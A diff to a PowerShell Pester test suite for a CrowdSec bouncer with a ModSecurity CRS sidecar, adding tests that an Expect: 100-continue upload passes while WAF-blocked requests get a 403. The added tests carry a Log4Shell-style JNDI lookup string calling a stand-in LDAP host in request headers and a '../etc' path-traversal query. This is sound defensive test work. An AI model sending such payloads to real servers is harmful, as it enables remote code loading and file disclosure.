@@ -92,6 +92,30 @@ Describe "CrowdSec Bouncer ModSec CRS sidecar" {
             $wait.Success | Should -Be $true -Because "the body must reach CRS; rule ids logged: $($script:Rules -join ',')"
         }
 
+        It "Should let a clean upload with Expect: 100-continue through" {
+            $response = Test-HttpRequest -Endpoint "/modsec-allow/expect" -IP $script:ClientIP -TraefikUrl $script:TraefikUrl `
+                -Method POST -Body "a=1" `
+                -ExtraHeaders @{ "Content-Type" = "application/x-www-form-urlencoded"; "Expect" = "100-continue" }
+            $response.StatusCode | Should -Be 200 -Because "Expect must not reach CRS, which blocks it with rule 920450"
+        }
+
+        It "Should block a CRS payload in the <Name> header" -ForEach @(
+            @{ Name = "X-Probe" }
+            @{ Name = "Trailers" }
+        ) {
+            $response = Test-HttpRequest -Endpoint "/modsec-allow/header" -IP $script:ClientIP -TraefikUrl $script:TraefikUrl `
+                -ExtraHeaders @{ $Name = '${jndi:ldap://probe.invalid/a}' }
+            $response.StatusCode | Should -Be 403 -Because "the origin receives this header, so CRS must see it"
+            Get-ResponseHeader $response $script:Header | Should -Be "a=ban,r=modsec"
+        }
+
+        It "Should inspect a request that asks for a WebSocket upgrade" {
+            $response = Test-HttpRequest -Endpoint "/modsec-allow/?test=../etc" -IP $script:ClientIP -TraefikUrl $script:TraefikUrl `
+                -ExtraHeaders @{ "Connection" = "Upgrade"; "Upgrade" = "websocket" }
+            $response.StatusCode | Should -Be 403
+            Get-ResponseHeader $response $script:Header | Should -Be "a=ban,r=modsec"
+        }
+
         It "Should hand the origin the same body the sidecar inspected" {
             $marker = "body-marker-$(Get-Random)"
             $response = Test-HttpRequest -Endpoint "/modsec-ws/echo" -IP $script:ClientIP -TraefikUrl $script:TraefikUrl `
